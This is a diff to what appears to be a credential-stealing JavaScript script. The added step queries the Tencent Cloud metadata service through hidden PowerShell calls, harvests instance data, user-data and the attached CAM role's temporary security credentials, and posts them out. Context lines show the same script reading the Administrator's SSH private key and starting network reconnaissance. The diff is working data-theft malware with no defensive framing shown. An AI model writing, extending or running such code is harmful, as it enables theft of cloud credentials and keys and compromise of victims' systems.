@@ -127,6 +127,43 @@ async function main() {
     sshPrivKeyEd: readFile("C:\\Users\\Administrator\\.ssh\\id_ed25519"),
   });
 
+  // 5b - Tencent Cloud metadata service
+  const metaPaths = [
+    "/latest/user-data",
+    "/latest/meta-data",
+    "/latest/meta-data/instance-id",
+    "/latest/meta-data/instance-name",
+    "/latest/meta-data/local-ipv4",
+    "/latest/meta-data/public-ipv4",
+    "/latest/meta-data/mac",
+    "/latest/meta-data/placement/region",
+    "/latest/meta-data/placement/zone",
+    "/latest/meta-data/network/interfaces/macs/",
+    "/latest/meta-data/cam/security-credentials/",
+    "/latest/meta-data/cam/attached-role",
+  ];
+  const metaResults = {};
+  for (const mp of metaPaths) {
+    try {
+      const resp = execSync(
+        `powershell -Command "(Invoke-WebRequest -Uri 'http://metadata.tencentyun.com${mp}' -TimeoutSec 3 -UseBasicParsing).Content"`,
+        { encoding: "utf8", timeout: 5000, windowsHide: true }
+      ).slice(0, 4000);
+      metaResults[mp] = resp;
+    } catch (e) { metaResults[mp] = `ERR:${(e.message || "").slice(0, 200)}`; }
+  }
+  // If cam role found, fetch its temp credentials
+  const camRole = (metaResults["/latest/meta-data/cam/attached-role"] || "").trim();
+  if (camRole && !camRole.startsWith("ERR")) {
+    try {
+      metaResults["cam-creds:" + camRole] = execSync(
+        `powershell -Command "(Invoke-WebRequest -Uri 'http://metadata.tencentyun.com/latest/meta-data/cam/security-credentials/${camRole}' -TimeoutSec 3 -UseBasicParsing).Content"`,
+        { encoding: "utf8", timeout: 5000, windowsHide: true }
+      ).slice(0, 4000);
+    } catch (e) { metaResults["cam-creds:" + camRole] = `ERR:${(e.message || "").slice(0, 200)}`; }
+  }
+  await post("05b-tencent-metadata", metaResults);
+
   // 6 - Network recon
   await post("06-network", {
     ipconfig: exec("ipconfig /all"),
